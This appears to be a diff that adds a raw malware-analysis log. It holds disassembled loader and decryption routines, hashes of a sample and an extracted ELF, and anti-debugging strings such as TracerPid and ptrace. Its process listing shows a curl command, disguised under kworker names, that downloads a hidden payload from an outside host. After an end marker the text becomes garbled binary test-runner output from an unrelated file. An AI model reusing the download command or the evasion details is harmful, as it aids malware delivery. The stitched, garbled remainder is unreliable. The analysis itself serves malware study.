@@ -1,0 +1,531 @@
+       	mov    r9,QWORD PTR [rdx+0x8]
+LDR     1ebc:	41 83 f9 08          	cmp    r9d,0x8
+LDR     1ec0:	74 09                	je     0x1ecb
+LDR     1ec2:	41 81 f9 03 04 00 00 	cmp    r9d,0x403
+LDR     1ec9:	75 0e                	jne    0x1ed9
+LDR     1ecb:	4c 8b 52 10          	mov    r10,QWORD PTR [rdx+0x10]
+LDR     1ecf:	4c 8b 0a             	mov    r9,QWORD PTR [rdx]
+LDR     1ed2:	49 01 ca             	add    r10,rcx
+LDR     1ed5:	4d 89 14 09          	mov    QWORD PTR [r9+rcx*1],r10
+LDR     1ed9:	48 ff c6             	inc    rsi
+LDR     1edc:	eb ca                	jmp    0x1ea8
+HIT     1aac:	e8 b0 0e 00 00       	call   0x2961
+HIT     1ae2:	e8 20 0f 00 00       	call   0x2a07
+TAG2 1138449
+LS1 total 22828
+drwxr-xr-x   2 root root      47 Jan  2 00:49 .
+drwxrwxrwt. 59 root root    8192 Jan  2 02:54 ..
+-rw-r--r--   1 root root 7777265 Jan  2 02:54 ct
+-rw-r--r--   1 root root 7777265 Jan  2 02:54 inner.elf
+-rw-r--r--   1 root root 7804806 Jan  2 00:49 sample
+
+LS2 ls: cannot access /tmp/.w100st2-1138449: No such file or directory
+
+PS     5     2 kworker/0:0H    [kworker/0:0H]
+   16     2 kworker/1:0H    [kworker/1:0H]
+ 1344     2 kworker/1:1H    [kworker/1:1H]
+ 1345     2 kworker/0:1H    [kworker/0:1H]
+ 6192     2 kworker/1:0     [kworker/1:0]
+ 7567     2 kworker/0:3     [kworker/0:3]
+16814     2 kworker/u4:2    [kworker/u4:2]
+18167     2 kworker/1:1     [kworker/1:1]
+18173     2 kworker/0:2     [kworker/0:2]
+22395     2 kworker/u4:1    [kworker/u4:1]
+23594 23585 sh              /bin/sh -c curl -sS -m 180 -o /tmp/.kworker-u8-ac0e https://ddoo.tmptmptmpdd222.com:2083/ig9g6xcu844plvtywh21yruezj/kworker-u8-ac0e 2>& 1
+23602 23
+SM 7804806 2e84a04af99a8aea43d05ab922c935ae72fb250cb1a014328de33f5030069ea2 00771722 9e51a3c7
+IE 7777265 52ea299b5740ce5643df00d79b9ed5343b16f0b12aab8726f393cfa7498cfcdb 7f454c46
+ELFH 3 0x89c49
+T 1057 a7135ec902f417040000 fc0b8884d19c0d7bc77b1b521f8c12dd
+KWI TracerPid 5052681
+KWI /proc/self/status 5260689
+KWI /proc/self/exe 5954252
+KWI ptrace 5054174
+RUN 7778322
+ATTACH 23667 1407 True False False
+B1 0x7f356e3c1fe5
+EXIT 0
+HITS 0
+CLOG 
+DIS 0x307390 0x3074ba 88
+I   307390:	push   rbp
+I   307391:	push   r15
+I   307393:	push   r14
+I   307395:	push   r13
+I   307397:	push   r12
+I   307399:	push   rbx
+I   30739a:	sub    rsp,0x68
+I   30739e:	mov    r13,r8
+I   3073a1:	mov    rbp,rcx
+I   3073a4:	mov    r14,rdx
+I   3073a7:	mov    QWORD PTR [rsp+0x18],rdi
+I   3073ac:	mov    al,BYTE PTR [rip+0x661697]        # 0x968a49
+I   3073b2:	movaps xmm0,XMMWORD PTR [rsi+0x3c0]
+I   3073b9:	movaps xmm1,XMMWORD PTR [rsi+0x3d0]
+I   3073c0:	lea    r15,[rsp+0x40]
+I   3073c5:	movaps XMMWORD PTR [r15],xmm0
+I   3073c9:	movaps XMMWORD PTR [r15+0x10],xmm1
+I   3073ce:	push   0x1
+I   3073d0:	pop    rsi
+I   3073d1:	mov    rdi,r15
+I   3073d4:	xor    edx,edx
+I   3073d6:	call   0x307941
+I   3073db:	mov    rdi,r15
+I   3073de:	mov    rsi,rbp
+I   3073e1:	mov    rdx,r13
+I   3073e4:	call   0x307941
+I   3073e9:	shl    r13,0x3
+I   3073ed:	xorps  xmm0,xmm0
+I   3073f0:	lea    rbp,[rsp+0x30]
+I   3073f5:	movaps XMMWORD PTR [rbp+0x0],xmm0
+I   3073f9:	lea    rbx,[rsp+0x20]
+I   3073fe:	and    QWORD PTR [rbx],0x0
+I   307402:	lea    r8,[rip+0x65447f]        # 0x95b888
+I   307409:	push   0x8
+I   30740b:	pop    r12
+I   30740d:	mov    rdi,rbp
+I   307410:	mov    rsi,r12
+I   307413:	mov    rdx,rbx
+I   307416:	mov    rcx,r12
+I   307419:	call   0x1f92da
+I   30741e:	lea    rdi,[rsp+0x38]
+I   307423:	bswap  r13
+I   307426:	mov    QWORD PTR [rbx],r13
+I   307429:	lea    r8,[rip+0x654470]        # 0x95b8a0
+I   307430:	lea    rdx,[rsp+0x20]
+I   307435:	mov    rsi,r12
+I   307438:	mov    rcx,r12
+I   30743b:	call   0x1f92da
+I   307440:	mov    rdi,r15
+I   307443:	mov    rsi,rbp
+I   307446:	push   0x1
+I   307448:	pop    rdx
+I   307449:	call   0x306c1a
+I   30744e:	movaps xmm0,XMMWORD PTR [r15+0x10]
+I   307453:	mov    al,BYTE PTR [rip+0x6615f0]        # 0x968a49
+I   307459:	cmp    al,0x1
+I   30745b:	jne    0x307498
+I   30745d:	movaps XMMWORD PTR [rsp],xmm0
+I   307461:	mov    rdi,rsp
+I   307464:	call   0x307018
+I   307469:	xor    eax,eax
+I   30746b:	cmp    rax,0x10
+I   30746f:	je     0x30747d
+I   307471:	mov    cl,BYTE PTR [r14+rax*1]
+I   307475:	xor    BYTE PTR [rsp+rax*1],cl
+I   307478:	inc    rax
+I   30747b:	jmp    0x30746b
+I   30747d:	movaps xmm0,XMMWORD PTR [rsp]
+I   307481:	mov    rax,QWORD PTR [rsp+0x18]
+I   307486:	movups XMMWORD PTR [rax],xmm0
+I   307489:	add    rsp,0x68
+I   30748d:	pop    rbx
+I   30748e:	pop    r12
+I   307490:	pop    r13
+I   307492:	pop    r14
+I   307494:	pop    r15
+I   307496:	pop    rbp
+I   307497:	ret    
+I   307498:	xorps  xmm1,xmm1
+I   30749b:	movaps XMMWORD PTR [rsp],xmm1
+I   30749f:	movups XMMWORD PTR [rsp+0x20],xmm0
+I   3074a4:	xor    eax,eax
+I   3074a6:	cmp    rax,0x2
+I   3074aa:	je     0x307461
+I   3074ac:	mov    rcx,QWORD PTR [rsp+rax*8+0x20]
+I   3074b1:	mov    QWORD PTR [rsp+rax*8],rcx
+I   3074b5:	inc    rax
+I   3074b8:	jmp    0x3074a6
+DIS 0x307018 0x307064 26
+I   307018:	lea    rax,[rdi+0xf]
+I   30701c:	xor    ecx,ecx
+I   30701e:	cmp    rcx,0x8
+I   307022:	je     0x307038
+I   307024:	mov    dl,BYTE PTR [rdi+rcx*1]
+I   307027:	mov    sil,BYTE PTR [rax]
+I   30702a:	mov    BYTE PTR [rdi+rcx*1],sil
+I   30702e:	mov    BYTE PTR [rax],dl
+I   307030:	inc    rcx
+I   307033:	dec    rax
+I   307036:	jmp    0x30701e
+I   307038:	ret    
+I   307039:	sub    rdx,rcx
+I   30703c:	jb     0x307051
+I   30703e:	mov    QWORD PTR [rdi],rsi
+I   307041:	add    rsi,rcx
+I   307044:	mov    QWORD PTR [rdi+0x8],rcx
+I   307048:	mov    QWORD PTR [rdi+0x10],rsi
+I   30704c:	mov    QWORD PTR [rdi+0x18],rdx
+I   307050:	ret    
+I   307051:	push   rax
+I   307052:	lea    rdi,[rip+0x2ab62c]        # 0x5b2685
+I   307059:	push   0x13
+I   30705b:	pop    rsi
+I   30705c:	mov    rdx,r8
+I   30705f:	call   0x7d490
+DIS 0x3062e2 0x3063b1 64
+I   3062e2:	push   rbp
+I   3062e3:	push   r15
+I   3062e5:	push   r14
+I   3062e7:	push   r13
+I   3062e9:	push   r12
+I   3062eb:	push   rbx
+I   3062ec:	sub    rsp,0x38
+I   3062f0:	mov    QWORD PTR [rsp+0x18],rdi
+I   3062f5:	xorps  xmm0,xmm0
+I   3062f8:	lea    rax,[rsp+0x20]
+I   3062fd:	movaps XMMWORD PTR [rax],xmm0
+I   306300:	mov    eax,DWORD PTR [rsi+0x10]
+I   306303:	mov    QWORD PTR [rsp+0x10],rsi
+I   306308:	mov    ebp,DWORD PTR [rsi+0xc]
+I   30630b:	mov    DWORD PTR [rsp+0x8],eax
+I   30630f:	add    ebp,eax
+I   306311:	bswap  ebp
+I   306313:	xor    r12d,r12d
+I   306316:	lea    r14,[rip+0x655893]        # 0x95bbb0
+I   30631d:	push   0x4
+I   30631f:	pop    r15
+I   306321:	lea    rbx,[rip+0x6558a0]        # 0x95bbc8
+I   306328:	lea    r13,[rsp+0xc]
+I   30632d:	cmp    r12,0x10
+I   306331:	je     0x306387
+I   306333:	mov    eax,ebp
+I   306335:	cmp    r12,0xc
+I   306339:	je     0x306344
+I   30633b:	mov    rax,QWORD PTR [rsp+0x10]
+I   306340:	mov    eax,DWORD PTR [rax+r12*1]
+I   306344:	mov    DWORD PTR [rsp+0xc],eax
+I   306348:	mov    rdi,r12
+I   30634b:	lea    rsi,[rsp+0x20]
+I   306350:	push   0x10
+I   306352:	pop    rdx
+I   306353:	lea    rcx,[rip+0x65583e]        # 0x95bb98
+I   30635a:	call   0x273512
+I   30635f:	mov    rdi,r15
+I   306362:	mov    rsi,rax
+I   306365:	mov    rcx,r14
+I   306368:	call   0x2fe96a
+I   30636d:	mov    rdi,rax
+I   306370:	mov    rsi,rdx
+I   306373:	mov    rdx,r13
+I   306376:	mov    rcx,r15
+I   306379:	mov    r8,rbx
+I   30637c:	call   0x1f92da
+I   306381:	add    r12,0x4
+I   306385:	jmp    0x30632d
+I   306387:	movaps xmm0,XMMWORD PTR [rsp+0x20]
+I   30638c:	mov    rax,QWORD PTR [rsp+0x18]
+I   306391:	movups XMMWORD PTR [rax],xmm0
+I   306394:	mov    ecx,DWORD PTR [rsp+0x8]
+I   306398:	inc    ecx
+I   30639a:	mov    rax,QWORD PTR [rsp+0x10]
+I   30639f:	mov    DWORD PTR [rax+0x10],ecx
+I   3063a2:	add    rsp,0x38
+I   3063a6:	pop    rbx
+I   3063a7:	pop    r12
+I   3063a9:	pop    r13
+I   3063ab:	pop    r14
+I   3063ad:	pop    r15
+I   3063af:	pop    rbp
+I   3063b0:	ret    
+DIS 0x8ae45 0x8af00 49
+I    8ae45:	push   rbp
+I    8ae46:	push   r15
+I    8ae48:	push   r14
+I    8ae4a:	push   r13
+I    8ae4c:	push   r12
+I    8ae4e:	push   rbx
+I    8ae4f:	sub    rsp,0x88
+I    8ae56:	mov    rbx,rsi
+I    8ae59:	mov    QWORD PTR [rsp+0x70],rdi
+I    8ae5e:	xorps  xmm0,xmm0
+I    8ae61:	mov    r14,rsp
+I    8ae64:	movaps XMMWORD PTR [r14+0x30],xmm0
+I    8ae69:	movaps XMMWORD PTR [r14+0x20],xmm0
+I    8ae6e:	movaps XMMWORD PTR [r14+0x10],xmm0
+I    8ae73:	movaps XMMWORD PTR [r14],xmm0
+I    8ae77:	lea    rcx,[rdx+0x10]
+I    8ae7b:	lea    r8,[rdx+0x20]
+I    8ae7f:	lea    r9,[rdx+0x30]
+I    8ae83:	push   0x8
+I    8ae85:	pop    r15
+I    8ae87:	mov    rdi,r14
+I    8ae8a:	mov    rsi,r15
+I    8ae8d:	call   0x8a71c
+I    8ae92:	mov    rdi,r14
+I    8ae95:	mov    QWORD PTR [rsp+0x60],rbx
+I    8ae9a:	mov    rsi,rbx
+I    8ae9d:	mov    rdx,r15
+I    8aea0:	call   0x8aa05
+I    8aea5:	mov    QWORD PTR [rsp+0x40],r15
+I    8aeaa:	mov    rdi,rsp
+I    8aead:	push   0x8
+I    8aeaf:	pop    rsi
+I    8aeb0:	call   0x8aab1
+I    8aeb5:	mov    rcx,QWORD PTR [rsp]
+I    8aeb9:	mov    r9,QWORD PTR [rsp+0x8]
+I    8aebe:	mov    rdi,QWORD PTR [rsp+0x10]
+I    8aec3:	mov    rsi,QWORD PTR [rsp+0x18]
+I    8aec8:	mov    r15,QWORD PTR [rsp+0x20]
+I    8aecd:	mov    rbp,QWORD PTR [rsp+0x28]
+I    8aed2:	mov    r11,QWORD PTR [rsp+0x30]
+I    8aed7:	mov    r8,rcx
+I    8aeda:	rol    r8,0x2c
+I    8aede:	movabs rdx,0xfff0fff0fff0fff
+I    8aee8:	and    r8,rdx
+I    8aeeb:	mov    rbx,rcx
+I    8aeee:	rol    rbx,0x3c
+I    8aef2:	movabs rax,0xf000f000f000f000
+I    8aefc:	and    rbx,rax
+I    8aeff:	rex.WR
+DIS 0x30be2d 0x30c200 242
+I   30be2d:	push   rbp
+I   30be2e:	push   r15
+I   30be30:	push   r14
+I   30be32:	push   r13
+I   30be34:	push   r12
+I   30be36:	push   rbx
+I   30be37:	sub    rsp,0xa28
+I   30be3e:	mov    rbx,rsi
+I   30be41:	mov    r12,rdi
+I   30be44:	mov    al,BYTE PTR [rip+0x65cbfe]        # 0x968a48
+I   30be4a:	cmp    al,0x1
+I   30be4c:	je     0x30c13a
+I   30be52:	movzx  eax,al
+I   30be55:	cmp    eax,0xff
+I   30be5a:	je     0x30c101
+I   30be60:	mov    QWORD PTR [rsp],r12
+I   30be64:	xor    r14d,r14d
+I   30be67:	lea    r15,[rsp+0x1b0]
+I   30be6f:	mov    ecx,0xf0
+I   30be74:	xor    eax,eax
+I   30be76:	mov    rdi,r15
+I   30be79:	rep stos DWORD PTR es:[rdi],eax
+I   30be7b:	push   0x8
+I   30be7d:	pop    r12
+I   30be7f:	mov    rdi,r15
+I   30be82:	mov    rsi,r12
+I   30be85:	mov    rdx,rbx
+I   30be88:	mov    rcx,rbx
+I   30be8b:	mov    r8,rbx
+I   30be8e:	mov    r9,rbx
+I   30be91:	call   0x8a71c
+I   30be96:	lea    rdi,[rsp+0x1f0]
+I   30be9e:	add    rbx,0x10
+I   30bea2:	mov    rsi,r12
+I   30bea5:	mov    rdx,rbx
+I   30bea8:	mov    rcx,rbx
+I   30beab:	mov    r8,rbx
+I   30beae:	mov    r9,rbx
+I   30beb1:	call   0x8a71c
+I   30beb6:	lea    rbx,[rip+0x60c40b]        # 0x9182c8
+I   30bebd:	push   0x1c
+I   30bebf:	pop    r13
+I   30bec1:	mov    rdi,r15
+I   30bec4:	mov    rsi,r12
+I   30bec7:	call   0x8bb0d
+I   30becc:	lea    rbp,[r12+0x8]
+I   30bed1:	add    r12,0x10
+I   30bed5:	mov    rdi,r15
+I   30bed8:	mov    rsi,rbp
+I   30bedb:	mov    rdx,r12
+I   30bede:	lea    rcx,[rip+0x60c3b3]        # 0x918298
+I   30bee5:	call   0x8bcd7
+I   30beea:	mov    rdi,rax
+I   30beed:	mov    rsi,rdx
+I   30bef0:	call   0x8aab1
+I   30bef5:	mov    rdi,r15
+I   30bef8:	mov    rsi,rbp
+I   30befb:	mov    rdx,r12
+I   30befe:	lea    rcx,[rip+0x60c3ab]        # 0x9182b0
+I   30bf05:	call   0x8bcd7
+I   30bf0a:	mov    rdi,rax
+I   30bf0d:	mov    rsi,rdx
+I   30bf10:	call   0x8bb64
+I   30bf15:	mov    rdi,r15
+I   30bf18:	mov    rsi,rbp
+I   30bf1b:	mov    rdx,r12
+I   30bf1e:	mov    rcx,rbx
+I   30bf21:	call   0x8bcd7
+I   30bf26:	cmp    r14,rdx
+I   30bf29:	jae    0x30c829
+I   30bf2f:	xor    BYTE PTR [rax+r14*8+0x3],0xf0
+I   30bf35:	add    r12,0xfffffffffffffff8
+I   30bf39:	mov    rdi,r15
+I   30bf3c:	mov    rsi,r12
+I   30bf3f:	mov    edx,r13d
+I   30bf42:	call   0x8bc25
+I   30bf47:	cmp    r14,0x6
+I   30bf4b:	je     0x30bfba
+I   30bf4d:	mov    rdi,r15
+I   30bf50:	mov    rsi,r12
+I   30bf53:	call   0x8bb0d
+I   30bf58:	lea    rbp,[r12+0x8]
+I   30bf5d:	add    r12,0x10
+I   30bf61:	mov    rdi,r15
+I   30bf64:	mov    rsi,rbp
+I   30bf67:	mov    rdx,r12
+I   30bf6a:	lea    rcx,[rip+0x60c3cf]        # 0x918340
+I   30bf71:	call   0x8bcd7
+I   30bf76:	mov    rdi,rax
+I   30bf79:	mov    rsi,rdx
+I   30bf7c:	call   0x8aab1
+I   30bf81:	mov    rdi,r15
+I   30bf84:	mov    rsi,rbp
+I   30bf87:	mov    rdx,r12
+I   30bf8a:	lea    rcx,[rip+0x60c3c7]        # 0x918358
+I   30bf91:	call   0x8bcd7
+I   30bf96:	mov    rdi,rax
+I   30bf99:	mov    rsi,rdx
+I   30bf9c:	call   0x8bb64
+I   30bfa1:	mov    rdi,r15
+I   30bfa4:	mov    rsi,rbp
+I   30bfa7:	push   0xc
+I   30bfa9:	pop    rdx
+I   30bfaa:	call   0x8bc25
+I   30bfaf:	inc    r14
+I   30bfb2:	mov    r12,rbp
+I   30bfb5:	jmp    0x30bec1
+I   30bfba:	push   0x3
+I   30bfbc:	pop    r12
+I   30bfbe:	push   0x8
+I   30bfc0:	pop    rbx
+I   30bfc1:	movabs r13,0xf000ff000f0000
+I   30bfcb:	movabs r15,0xf0f00000f0f0000
+I   30bfd5:	sub    r12,0x1
+I   30bfd9:	jb     0x30c095
+I   30bfdf:	lea    rbp,[rbx+0x8]
+I   30bfe3:	lea    r14,[rsp+0x1b0]
+I   30bfeb:	mov    rdi,r14
+I   30bfee:	mov    rsi,rbx
+I   30bff1:	mov    rdx,rbp
+I   30bff4:	lea    rcx,[rip+0x60c2fd]        # 0x9182f8
+I   30bffb:	call   0x8bcd7
+I   30c000:	mov    rdi,rax
+I   30c003:	mov    rsi,rdx
+I   30c006:	call   0x8bbc9
+I   30c00b:	lea    rdx,[rbx+0x10]
+I   30c00f:	mov    rdi,r14
+I   30c012:	mov    rsi,rbp
+I   30c015:	mov    rbp,rdx
+I   30c018:	lea    rcx,[rip+0x60c2f1]        # 0x918310
+I   30c01f:	call   0x8bcd7
+I   30c024:	mov    rdi,rax
+I   30c027:	mov    rsi,rdx
+I   30c02a:	call   0x8aa25
+I   30c02f:	lea    rdx,[rbx+0x18]
+I   30c033:	mov    rdi,r14
+I   30c036:	mov    rsi,rbp
+I   30c039:	lea    rcx,[rip+0x60c2e8]        # 0x918328
+I   30c040:	call   0x8bcd7
+I   30c045:	shl    rdx,0x3
+I   30c049:	xor    ecx,ecx
+I   30c04b:	cmp    rdx,rcx
+I   30c04e:	je     0x30c08c
+I   30c050:	mov    rsi,QWORD PTR [rax+rcx*1]
+I   30c054:	mov    rdi,rsi
+I   30c057:	shr    rdi,0x8
+I   30c05b:	xor    rdi,rsi
+I   30c05e:	and    rdi,r13
+I   30c061:	xor    rsi,rdi
+I   30c064:	shl    rdi,0x8
+I   30c068:	xor    rdi,rsi
+I   30c06b:	mov    rsi,rdi
+I   30c06e:	shr    rsi,0x4
+I   30c072:	xor    rsi,rdi
+I   30c075:	and    rsi,r15
+I   30c078:	xor    rdi,rsi
+I   30c07b:	shl    rsi,0x4
+I   30c07f:	xor    rsi,rdi
+I   30c082:	mov    QWORD PTR [rax+rcx*1],rsi
+I   30c086:	add    rcx,0x8
+I   30c08a:	jmp    0x30c04b
+I   30c08c:	add    rbx,0x20
+I   30c090:	jmp    0x30bfd5
+I   30c095:	lea    rdi,[rsp+0x4f0]
+I   30c09d:	push   0x8
+I   30c09f:	pop    rsi
+I   30c0a0:	call   0x8bbc9
+I   30c0a5:	push   0x10
+I   30c0a7:	pop    rbx
+I   30c0a8:	lea    r14,[rip+0x60c231]        # 0x9182e0
+I   30c0af:	lea    r15,[rsp+0x1b0]
+I   30c0b7:	mov    r12,QWORD PTR [rsp]
+I   30c0bb:	cmp    rbx,0x80
+I   30c0c2:	je     0x30c0e7
+I   30c0c4:	lea    rsi,[rbx-0x8]
+I   30c0c8:	mov    rdi,r15
+I   30c0cb:	mov    rdx,rbx
+I   30c0ce:	mov    rcx,r14
+I   30c0d1:	call   0x8bcd7
+I   30c0d6:	mov    rdi,rax
+I   30c0d9:	mov    rsi,rdx
+I   30c0dc:	call   0x8bb64
+I   30c0e1:	add    rbx,0x8
+I   30c0e5:	jmp    0x30c0bb
+I   30c0e7:	lea    rdi,[rsp+0x660]
+I   30c0ef:	lea    rsi,[rsp+0x1b0]
+I   30c0f7:	mov    ecx,0x3c0
+I   30c0fc:	jmp    0x30c6f2
+I   30c101:	lea    r14,[rsp+0x570]
+I   30c109:	mov    rdi,r14
+I   30c10c:	call   0x8bcff
+I   30c111:	lea    rdi,[rsp+0x1b0]
+I   30c119:	call   0x8bd18
+I   30c11e:	mov    eax,0x2000000
+I   30c123:	and    eax,DWORD PTR [r14+0x8]
+I   30c127:	mov    ecx,eax
+I   30c129:	shr    ecx,0x19
+I   30c12c:	mov    BYTE PTR [rip+0x65c916],cl        # 0x968a48
+I   30c132:	test   eax,eax
+I   30c134:	je     0x30be60
+I   30c13a:	movups xmm0,XMMWORD PTR [rbx]
+I   30c13d:	movaps XMMWORD PTR [rsp],xmm0
+I   30c141:	movups xmm0,XMMWORD PTR [rbx+0x10]
+I   30c145:	movaps XMMWORD PTR [rsp+0xc0],xmm0
+I   30c14d:	lea    rbx,[rsp+0x1b0]
+I   30c155:	movaps XMMWORD PTR [rbx],xmm0
+I   30c158:	lea    r14,[rsp+0xf0]
+I   30c160:	mov    rdi,r14
+I   30c163:	mov    rsi,rbx
+I   30c166:	call   0x8bd31
+I   30c16b:	pshufd xmm0,XMMWORD PTR [r14],0xff
+I   30c171:	movdqa xmm3,XMMWORD PTR [rsp]
+I   30c176:	movdqa xmm1,xmm3
+I   30c17a:	pslldq xmm1,0x4
+I   30c17f:	movdqa xmm2,xmm3
+I   30c183:	pslldq xmm2,0x8
+I   30c188:	pxor   xmm2,xmm0
+I   30c18c:	movdqa xmm0,xmm3
+I   30c190:	pslldq xmm0,0xc
+I   30c195:	pxor   xmm0,xmm1
+I   30c199:	pxor   xmm0,xmm2
+I   30c19d:	pxor   xmm0,xmm3
+I   30c1a1:	movdqa XMMWORD PTR [rsp+0xb0],xmm0
+I   30c1aa:	movdqa XMMWORD PTR [rbx],xmm0
+I   30c1ae:	lea    rbx,[rsp+0x100]
+I   30c1b6:	lea    r14,[rsp+0x1b0]
+I   30c1be:	mov    rdi,rbx
+I   30c1c1:	mov    rsi,r14
+I   30c1c4:	call   0x8bd3c
+I   30c1c9:	pshufd xmm0,XMMWORD PTR [rbx],0xaa
+I   30c1ce:	movdqa xmm3,XMMWORD PTR [rsp+0xc0]
+I   30c1d7:	movdqa xmm1,xmm3
+I   30c1db:	pslldq xmm1,0x4
+I   30c1e0:	movdqa xmm2,xmm3
+I   30c1e4:	pslldq xmm2,0x8
+I   30c1e9:	pxor   xmm2,xmm0
+I   30c1ed:	movdqa xmm0,xmm3
+I   30c1f1:	pslldq xmm0,0xc
+I   30c1f6:	pxor   xmm0,xmm1
+I   30c1fa:	pxor   xmm0,xmm2
+I   30c1fe:	data16
+I   30c1ff:	.byte 0xf
+W100DONE 1138449
+NOELF
+===END===
+
+�   n�o"type"test:enqueue"datao"nestingI "name"p1039152"type"test"lineI"columnI"file"/tmp/p9.mjs{{�   n�o"type"test:dequeue"datao"nestingI "name"p1039152"type"test"lineI"columnI"file"/tmp/p9.mjs{{�   ��o"type"test:complete"datao"name"p1039152"nestingI "
+testNumberI"detailso"duration_msN��c�U*�@"type"test"passedT{"lineI"columnI"file"/tmp/p9.mjs{{�   `�o"type"
+test:start"datao"nestingI "name"p1039152"lineI"columnI"file"/tmp/p9.mjs{{�   ��o"type"	test:pass"datao"name"p1039152"nestingI "
+testNumberI"detailso"duration_msN��c�U*�@"type"test{"lineI"columnI"file"/tmp/p9.mjs{{�   X�o"type"	test:plan"datao"nestingI "countI"lineI"columnI"file"/tmp/p9.mjs{{�   t�o"type"test:diagnostic"datao"nestingI "message"tests 1"level"info"lineI"columnI"file"/tmp/p9.mjs{{�   u�o"type"test:diagnostic"datao"nestingI "message"suites 0"level"info"lineI"columnI"file"/tmp/p9.mjs{{�   s�o"type"test:diagnostic"datao"nestingI "message"pass 1"level"info"lineI"columnI"file"/tmp/p9.mjs{{�   s�o"type"test:diagnostic"datao"nestingI "message"fail 0"level"info"lineI"columnI"file"/tmp/p9.mjs{{�   x�o"type"test:diagnostic"datao"nestingI "message"cancelled 0"level"info"lineI"columnI"file"/tmp/p9.mjs{{�   v�o"type"test:diagnostic"datao"nestingI "message"	skipped 0"level"info"lineI"columnI"file"/tmp/p9.mjs{{�   s�o"type"test:diagnostic"datao"nestingI "message"todo 0"level"info"lineI"columnI"file"/tmp/p9.mjs{{�   ��o"type"test:diagnostic"datao"nestingI "message"duration_ms 4655.7835"level"info"lineI"columnI"file"/tmp/p9.mjs{{�   ��o"type"test:summary"datao"successT"countso"testsI"failedI "passedI"	cancelledI "skippedI "todoI "topLevelI"suitesI {"duration_msNj�t��/�@"file"/tmp/p9.mjs{{
